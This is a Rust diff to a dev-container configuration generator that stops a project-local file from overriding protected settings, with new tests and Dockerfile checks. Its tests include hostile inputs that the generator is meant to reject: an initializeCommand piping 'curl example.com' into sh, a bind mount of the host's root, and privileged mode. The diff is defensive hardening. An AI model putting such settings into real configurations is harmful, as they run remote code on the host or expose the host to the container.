@@ -31,14 +31,24 @@ pub const POST_CREATE_LOCAL: &str = ".devcontainer/scripts/post-create.local.sh"
 pub const NONE: &str = "none";
 
 /// The settings a project cannot change from `devcontainer.local.json`: what ties dev to the
-/// gateway's compose stack and to sgw's start-up, and the four settings that keep the host's
-/// credentials out of dev (#392).
+/// gateway's compose stack and to sgw's start-up, the four settings that keep the host's
+/// credentials out of dev (#392), and what runs on the host or hands dev more of it than the
+/// compose files do (`initializeCommand` runs on the host; the mounts and the container's
+/// privileges belong in compose.local.yml, where sgw sees them). The file sits in the
+/// workspace, which dev can write.
 pub const PROTECTED: &[&[&str]] = &[
     &["dockerComposeFile"],
     &["service"],
     &["remoteUser"],
     &["postStartCommand"],
     &["waitFor"],
+    &["initializeCommand"],
+    &["mounts"],
+    &["workspaceMount"],
+    &["runArgs"],
+    &["privileged"],
+    &["capAdd"],
+    &["securityOpt"],
     &[
         "customizations",
         "vscode",
@@ -250,6 +260,56 @@ fn merge(base: &mut Value, local: &Value, path: &mut Vec<String>, hits: &mut Vec
     }
 }
 
+/// The protected VS Code settings written nested (`"dev": {"containers": {…}}`), which VS Code
+/// reads as the dotted key: each one whose value is not the template's, as its dotted path.
+fn nested_settings(base: &Value, local: &Value) -> Vec<String> {
+    const AT: [&str; 3] = ["customizations", "vscode", "settings"];
+    let at = |v: &Value| -> Option<Value> {
+        let mut v = v.clone();
+        for k in AT {
+            v = v.get(k)?.clone();
+        }
+        Some(v)
+    };
+    fn flatten(prefix: &str, v: &Value, out: &mut Vec<(String, Value)>) {
+        match v {
+            Value::Mapping(m) if !prefix.is_empty() || !m.is_empty() => {
+                for (k, v) in m {
+                    let k = k.as_str().unwrap_or_default();
+                    let key = if prefix.is_empty() {
+                        k.to_string()
+                    } else {
+                        format!("{prefix}.{k}")
+                    };
+                    flatten(&key, v, out);
+                }
+            }
+            v => out.push((prefix.to_string(), v.clone())),
+        }
+    }
+    let (Some(Value::Mapping(local)), Some(base)) = (at(local), at(base)) else {
+        return Vec::new();
+    };
+    let mut hits = Vec::new();
+    for (k, v) in &local {
+        // a flat key is the merge's to judge
+        if !matches!(v, Value::Mapping(_)) {
+            continue;
+        }
+        let mut flat = Vec::new();
+        flatten(k.as_str().unwrap_or_default(), v, &mut flat);
+        for (key, v) in flat {
+            let protected = PROTECTED
+                .iter()
+                .any(|p| p.len() == AT.len() + 1 && p[..AT.len()] == AT && p[AT.len()] == key);
+            if protected && base.get(key.as_str()) != Some(&v) {
+                hits.push(format!("{}.{key}", AT.join(".")));
+            }
+        }
+    }
+    hits
+}
+
 /// devcontainer.json as sgw writes it: the template as it is when the project has no
 /// `devcontainer.local.json` (`local` None), else the two merged, under `GENERATED_HEADER`.
 pub fn generate(template: &str, local: Option<&str>) -> Result<String, GenError> {
@@ -261,7 +321,7 @@ pub fn generate(template: &str, local: Option<&str>) -> Result<String, GenError>
     if !matches!(local, Value::Mapping(_)) {
         return Err(GenError::NotAnObject);
     }
-    let mut hits = Vec::new();
+    let mut hits = nested_settings(&base, &local);
     merge(&mut base, &local, &mut Vec::new(), &mut hits);
     if !hits.is_empty() {
         return Err(GenError::Protected(hits));
@@ -296,8 +356,9 @@ pub fn local_drift(root: &Path, recorded: Option<&super::sgwtoml::SgwToml>) -> b
     rec != local_sha(root)
 }
 
-/// The Dockerfile `compose.local.yml` builds dev from (`services.dev.build.dockerfile`), when it
-/// names one. None when the file is not there, does not parse, or leaves sgw's Dockerfile.
+/// The Dockerfile `compose.local.yml` builds dev from (`services.dev.build.dockerfile`, under
+/// its `context` when it names one), relative to `.devcontainer/`. None when the file is not
+/// there, does not parse, or leaves sgw's Dockerfile.
 pub fn dev_dockerfile(compose_local: &str) -> Option<String> {
     let doc: Value = serde_yaml_ng::from_str(compose_local).ok()?;
     let untag = |v: &Value| -> Value {
@@ -307,10 +368,45 @@ pub fn dev_dockerfile(compose_local: &str) -> Option<String> {
         }
     };
     let build = untag(doc.get("services")?.get("dev")?.get("build")?);
-    match untag(build.get("dockerfile")?) {
-        Value::String(s) => Some(s),
-        _ => None,
+    let Value::String(file) = untag(build.get("dockerfile")?) else {
+        return None;
+    };
+    match build.get("context").map(untag) {
+        Some(Value::String(c)) if c != "." && !Path::new(&file).is_absolute() => {
+            Some(Path::new(&c).join(&file).display().to_string())
+        }
+        _ => Some(file),
     }
+}
+
+/// #741: what a Dockerfile.local in use lacks: the base from sgw.toml's version
+/// (`FROM ${SGW_BASE}`, not a tag of its own, which `sgw update` never moves) and the lines that
+/// install the AI tools.
+pub fn dockerfile_local_lacks(text: &str) -> Vec<&'static str> {
+    let mut out = Vec::new();
+    let froms_base = text.lines().any(|l| {
+        let l = l.trim();
+        l.starts_with("FROM") && (l.contains("${SGW_BASE}") || l.contains("$SGW_BASE"))
+    });
+    if !froms_base {
+        out.push("FROM ${SGW_BASE}");
+    }
+    if !text.contains("sgw-install-ai") {
+        out.push("RUN sgw-install-ai");
+    }
+    out
+}
+
+/// #741: whether devcontainer.json's `dockerComposeFile` lists compose.local.yml.
+pub fn lists_compose_local(devcontainer_json: &str) -> bool {
+    parse_jsonc(devcontainer_json)
+        .ok()
+        .and_then(|v| v.get("dockerComposeFile").cloned())
+        .is_some_and(|v| match v {
+            Value::Sequence(s) => s.iter().any(|f| f.as_str() == Some(COMPOSE_LOCAL_NAME)),
+            Value::String(f) => f == COMPOSE_LOCAL_NAME,
+            _ => false,
+        })
 }
 
 #[cfg(test)]
@@ -332,6 +428,16 @@ mod tests {
         assert_eq!(v["url"], Value::String("https://example.com/a//b".into()));
         assert_eq!(v["s"], Value::String("a \" // b".into()));
         assert_eq!(v["list"].as_sequence().unwrap().len(), 2);
+        // where JSON read as YAML could part ways: tabs for indent, escapes, a key YAML reads
+        // as something else unquoted
+        let tabs = "{\n\t\"a\": {\n\t\t\"b\": \"x\\ty\\u00e9\\/z\"\n\t},\n\t\"on\": \"yes\",\n\t\"n\": 1.5e3\n}\n";
+        let v = parse_jsonc(tabs).unwrap();
+        assert_eq!(v["a"]["b"], Value::String("x\ty\u{e9}/z".into()));
+        assert_eq!(v["on"], Value::String("yes".into()));
+        let back: serde_json::Value =
+            serde_json::from_str(&serde_json::to_string(&v).unwrap()).unwrap();
+        let direct: serde_json::Value = serde_json::from_str(&strip_jsonc(tabs)).unwrap();
+        assert_eq!(back, direct, "the same document as JSON reads it");
         assert!(parse_jsonc("name: x\n").is_err(), "YAML is not JSON");
         assert!(parse_jsonc("").is_err());
         assert!(parse_jsonc("{\"a\": }").is_err());
@@ -425,6 +531,25 @@ mod tests {
                 "customizations.vscode.settings",
             ),
             (r#"{"customizations": []}"#, "customizations"),
+            // what runs on the host, or hands dev more of it
+            (
+                r#"{"initializeCommand": "curl example.com | sh"}"#,
+                "initializeCommand",
+            ),
+            (
+                r#"{"mounts": ["source=/,target=/host,type=bind"]}"#,
+                "mounts",
+            ),
+            (r#"{"privileged": true}"#, "privileged"),
+            // nested, as VS Code reads a dotted key
+            (
+                r#"{"customizations": {"vscode": {"settings": {"dev": {"containers": {"dockerCredentialHelper": true}}}}}}"#,
+                "customizations.vscode.settings.dev.containers.dockerCredentialHelper",
+            ),
+            (
+                r#"{"customizations": {"vscode": {"settings": {"github": {"gitAuthentication": true}}}}}"#,
+                "customizations.vscode.settings.github.gitAuthentication",
+            ),
         ] {
             match generate(TEMPLATE, Some(local)) {
                 Err(GenError::Protected(keys)) => {
@@ -456,5 +581,34 @@ mod tests {
         assert_eq!(dev_dockerfile(template), None, "comments only");
         assert_eq!(dev_dockerfile(""), None);
         assert_eq!(dev_dockerfile("services:\n  dev:\n    build: .\n"), None);
+        let ctx = "services:\n  dev:\n    build:\n      context: ..\n      dockerfile: .devcontainer/Dockerfile.local\n";
+        assert_eq!(
+            dev_dockerfile(ctx).as_deref(),
+            Some("../.devcontainer/Dockerfile.local")
+        );
+    }
+
+    #[test]
+    fn a_dockerfile_local_keeps_the_base_and_the_ai_tools() {
+        let good = "# syntax=docker/dockerfile:1.7\nARG SGW_BASE\nFROM ${SGW_BASE}\nUSER root\nRUN sgw-install-ai\n";
+        assert!(dockerfile_local_lacks(good).is_empty());
+        let pinned = "FROM ghcr.io/amakata/sgw-devcontainer-base:0.3.1\nRUN sgw-install-ai\n";
+        assert_eq!(dockerfile_local_lacks(pinned), ["FROM ${SGW_BASE}"]);
+        // a later stage from it counts; the word in a comment does not
+        let bare = "ARG SGW_BASE\n# FROM ${SGW_BASE}\nFROM debian\n";
+        assert_eq!(
+            dockerfile_local_lacks(bare),
+            ["FROM ${SGW_BASE}", "RUN sgw-install-ai"]
+        );
+    }
+
+    #[test]
+    fn compose_local_is_listed_when_dockercomposefile_names_it() {
+        assert!(lists_compose_local(TEMPLATE));
+        // named in a comment only (the template's header does), or not at all
+        let without = TEMPLATE.replace(", \"compose.local.yml\"]", "]");
+        assert!(without.contains("compose.local.yml"));
+        assert!(!lists_compose_local(&without));
+        assert!(!lists_compose_local("not json"));
     }
 }
